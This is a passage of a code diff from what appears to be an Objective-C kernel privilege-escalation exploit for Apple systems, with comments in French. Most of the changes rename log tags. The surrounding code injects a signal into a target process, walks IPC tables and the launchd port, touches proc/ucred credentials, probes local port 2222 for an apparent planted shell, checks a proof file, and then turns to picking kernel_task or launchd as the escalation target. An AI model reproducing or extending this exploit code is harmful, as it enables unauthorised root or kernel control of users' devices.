-                        @"siglist=%#x ops=%d", chkAct, chkTramp,
-                        (uint32_t)((chkSig >> 32) & 0xffffffffULL), b1bOps]];
+                        @"S38_CLEAN livre=1 ops=%d", b1bOps]];
                 } else if (inject) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S37_LAISSE_ARME livre=0 — le signal reste arme "
-                        @"dans %d ; relancer avec KRW_INJECT=0 pour relever",
-                        targetPid]];
+                        @"S38_LAISSE_ARME livre=0 — le signal reste arme "
+                        @"dans %d", targetPid]];
                 }
 
-                // ---------- 5) le port 2222 repond-il ? ----------
+                // ---------- 7) le port 2222 ----------
                 {
                     int s = socket(AF_INET, SOCK_STREAM, 0);
                     struct sockaddr_in sa;
@@ -2668,11 +2465,11 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                         ? connect(s, (struct sockaddr *)&sa, sizeof(sa)) : -1;
                     int e = errno;
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S37_PORT2222 rc=%d errno=%d", c, e]];
+                        @"S38_PORT2222 rc=%d errno=%d", c, e]];
                     if (s >= 0) close(s);
                 }
 
-                // ---------- 6) la preuve ----------
+                // ---------- 8) la preuve ----------
                 NSString *content = nil;
                 if (proofPath) {
                     content = [NSString stringWithContentsOfFile:proofPath
@@ -2680,18 +2477,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                                                           error:nil];
                 }
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S37_PROOF present=%d contenu=%@", content ? 1 : 0,
+                    @"S38_PROOF present=%d contenu=%@", content ? 1 : 0,
                     content ?: @"(absent)"]];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S37_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
+                @"S38_RESULT ops=%d budget=%d", b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v200: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v201: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
